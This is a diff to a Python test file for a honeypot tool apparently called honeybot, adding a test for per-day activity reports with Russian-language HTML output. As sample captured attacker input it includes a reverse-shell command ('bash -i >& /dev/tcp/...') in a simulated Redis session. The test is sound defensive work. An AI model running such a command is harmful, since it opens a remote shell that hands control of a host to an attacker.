@@ -53,6 +53,8 @@ async def test_report_files_keep_attacks_and_drop_secrets(tmp_path):
     assert data["auth"]["accepted"] == 1
     assert data["timeline"]
     assert sum(row["n"] for row in data["timeline"]) == 2
+    assert data["days"]
+    assert sum(row["sessions"] for row in data["days"]) == 2
     assert data["notable"][0]["primary_intent"] == "fetch_and_run"
     assert any(row["path"] == "/.env" for row in data["top_paths"])
     assert data["events"][0]["kind"] == "limit"
@@ -90,6 +92,9 @@ async def test_report_files_keep_attacks_and_drop_secrets(tmp_path):
     assert payload["summary"]["open_sessions"] == 0
     assert payload["top_banners"][0]["banner"] == "SSH-2.0-scanner"
     assert payload["top_statuses"][0]["status"] == 404
+    assert payload["days"][0]["sessions"] == 2
+    assert "По дням" in html
+    assert "id='day-" in html
 
 
 def test_report_hides_binary_fragments():
@@ -167,6 +172,66 @@ def test_csv_quotes_formula_cells():
     assert "'=1+1" in text
     assert "'+calc" in text
     assert text.startswith("\ufeff")
+
+
+async def test_report_splits_activity_by_day(tmp_path, monkeypatch):
+    from honeybot import store as store_mod
+
+    stamps = iter(
+        [
+            "2026-10-07T18:51:00+00:00",
+            "2026-10-07T18:51:01+00:00",
+            "2026-10-07T18:51:02+00:00",
+            "2026-10-07T18:51:03+00:00",
+            "2026-10-12T11:56:00+00:00",
+            "2026-10-12T11:56:01+00:00",
+            "2026-10-12T11:56:02+00:00",
+            "2026-10-12T11:56:03+00:00",
+        ]
+    )
+    monkeypatch.setattr(store_mod, "utcnow", lambda: next(stamps, "2026-10-12T12:00:00+00:00"))
+    store = Store(tmp_path / "t.db", 8)
+    await store.start()
+    try:
+        assert await store.open_session("dayold", "157.245.47.90", 40000, 2222, "ssh")
+        await store.add_command("dayold", "uname -a", "exec", normalize("uname -a"), 0)
+        await store.upsert_ip({"ip": "157.245.47.90", "org": "DigitalOcean", "country": "US"})
+        await _finish(store, "dayold", banner="SSH-2.0-Go", bytes_in=40)
+        assert await store.open_session("daynew", "118.121.207.63", 40001, 6379, "redis")
+        await store.add_command(
+            "daynew",
+            "bash -i >& /dev/tcp/8.8.8.8/4444",
+            "exec",
+            normalize("bash -i >& /dev/tcp/8.8.8.8/4444"),
+            0,
+        )
+        await store.upsert_ip({"ip": "118.121.207.63", "org": "CHINANET", "country": "CN"})
+        await _finish(store, "daynew", bytes_in=80)
+        await store.add_event("daynew", "limit", "118.121.207.63")
+        data = await store.report()
+    finally:
+        await store.stop()
+
+    days = {row["day"]: row for row in data["days"]}
+    assert set(days) == {"2026-10-07", "2026-10-12"}
+    assert days["2026-10-07"]["sessions"] == 1
+    assert days["2026-10-12"]["sessions"] == 1
+    assert days["2026-10-12"]["notable"] == 1
+    assert any(item["intent"] == "recon_host" for item in days["2026-10-07"]["top_intents"])
+    html = render_html(data)
+    markdown = render_markdown(data)
+    payload = json.loads(report_json(data))
+    assert "7 октября 2026" in html
+    assert "12 октября 2026" in html
+    assert "Сессий не было" in html
+    assert "8 октября 2026" in html
+    assert "id='day-2026-10-07'" in html
+    assert "id='day-2026-10-12'" in html
+    assert html.find("12 октября 2026") < html.find("7 октября 2026")
+    assert "Лидер по сессиям: 157.245.47.90" in html
+    assert "###" in markdown and "октября 2026" in markdown
+    assert payload["days"][0]["day"] == "2026-10-12"
+    assert payload["days"][1]["day"] == "2026-10-07"
 
 
 def test_html_tables_do_not_glyph_wrap_or_hide_small_bars():
